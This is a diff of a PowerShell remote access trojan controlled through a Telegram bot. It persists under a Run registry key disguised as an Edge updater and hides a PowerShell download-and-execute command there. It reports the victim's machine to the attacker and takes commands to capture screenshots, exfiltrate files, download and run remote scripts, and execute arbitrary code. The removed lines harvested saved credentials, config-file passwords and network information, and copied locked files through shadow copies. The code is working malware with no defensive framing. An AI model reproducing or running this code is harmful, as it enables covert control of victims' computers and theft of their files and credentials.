@@ -9,18 +9,8 @@ $mx=New-Object Threading.Mutex($false,'TgB1');if(-not $mx.WaitOne(0)){exit}
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
 $o="$d\off";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
 try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value ('conhost.exe --headless -- powershell -w h -nop -c "iex(iwr '''+$U+''' -UseBasicParsing).Content"')|Out-Null}catch{}
-function T($x){if(-not $x){$x='ok'};$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
+function T($x){$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
 function G($p){&$CU -s --max-time 180 -F "chat_id=$c" -F "document=@$p" "$TG$tk/sendDocument"|Out-Null}
-function LS($p){$a=@();Get-ChildItem $p -Force -EA 0|%{$a+="$($_.LastWriteTime) $($_.Length) $($_.Name)"};$a -join "`n"}
-function SS(){Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force}
-function PUT($u,$p){&$CU -s --max-time 120 -o $p $u}
-function RUN($u){&$CU -s -o "$d\k.ps1" $u;Start-Process conhost.exe -ArgumentList "--headless -- powershell -w h -nop -c `"iex(gc '$d\k.ps1' -Raw)`"" -WindowStyle Hidden}
-function CFG{$a=@();foreach($p in "$env:APPDATA","$env:LOCALAPPDATA",'C:\ProgramData','C:\Program Files'){Get-ChildItem $p -Recurse -File -EA 0|?{$_.Extension -match '^\.(udl|ini|cfg|config)$'}|%{try{$t=Get-Content $_.FullName -Raw -EA 0;if($t -match 'password|data source'){$a+="== "+$_.FullName;$a+=($t -split "`n"|?{$_ -match 'password|source|user|server'}|%{$_.Trim()})}}catch{}}};if($a){$a -join "`n"}else{'nada'}}
-function CRED{$a=@();$a+=(cmdkey /list 2>&1|Out-String);$a+=(net use 2>&1|Out-String);$a+=(Get-ChildItem C:\ -Include *.rdp -Recurse -EA 0|%{$_.FullName});$a -join "`n"}
-function SH{$a=@();$a+=(net share 2>&1|Out-String);$a+=(net view 2>&1|Out-String);$a+=(arp -a 2>&1|Out-String);$a -join "`n"}
-function WHO{$a=@();$a+=(whoami /priv 2>&1|Out-String);$a+=(quser 2>&1|Out-String);$a+=(Get-CimInstance Win32_ComputerSystem|%{$_.Domain});$a -join "`n"}
-function ES($s,$t){esentutl /y /vss $s /d $t 2>&1|Out-String}
-function ZP($s,$k){7zr.exe a "-p$k" -mhe=on "$s.7z" $s 2>&1|Out-String}
 Start-Sleep (Get-Random -Max $JM)
 T "vivo: $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
 while($true){
@@ -29,21 +19,14 @@ foreach($u in (($r|ConvertFrom-Json).result)){
 $off=$u.update_id+1;$off|Set-Content $o
 if("$($u.message.chat.id)" -ne "$c"){continue}
 $x=$u.message.text;if(-not $x){continue}
-switch -regex ($x){
-'^die'{T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;exit;break}
-'^ss'{T (SS);break}
-'^ls (.+)'{T (LS ($matches[1] -replace '"',''));break}
-'^get (.+)'{G ($matches[1] -replace '"','');break}
-'^put (\S+) (.+)'{PUT $matches[1] ($matches[2] -replace '"','');T 'ok';break}
-'^run (\S+)'{RUN $matches[1];T 'ok';break}
-'^cfg'{T 'ok';T (CFG);break}
-'^cred'{T (CRED);break}
-'^sh'{T (SH);break}
-'^who'{T (WHO);break}
-'^esent (.+)\|(.+)'{T (ES $matches[1] $matches[2]);break}
-'^zip (.+)\|(.+)'{T (ZP $matches[1] $matches[2]);break}
-'^sleep (\d+)'{Start-Sleep $matches[1];T 'dormi';break}
-default{$y=try{(Invoke-Expression $x 2>&1|Out-String)}catch{$_.Exception.Message};if(-not $y){$y='(sin salida)'};T $y}
-}
+if($x -eq 'die'){T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;exit}
+if($x -eq 'ss'){try{Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force}catch{T "ERR $_"};continue}
+if($x.StartsWith('get ')){G ($x.Substring(4) -replace '"','');continue}
+if($x.StartsWith('put ')){$k=$x.Substring(4);$n=$k.IndexOf(' ');&$CU -s -o ($k.Substring($n+1) -replace '"','') $k.Substring(0,$n);T 'ok';continue}
+if($x.StartsWith('run ')){&$CU -s -o "$d\k.ps1" $x.Substring(4);Start-Process conhost.exe -ArgumentList "--headless -- powershell -w h -nop -c `"iex(gc '$d\k.ps1' -Raw)`"" -WindowStyle Hidden;T 'ok';continue}
+$y=try{(Invoke-Expression $x 2>&1|Out-String)}catch{$_.Exception.Message}
+if(-not $y){$y='(sin salida)'}
+T $y
 }
 Start-Sleep (Get-Random -Min 25 -Max 70)
+}
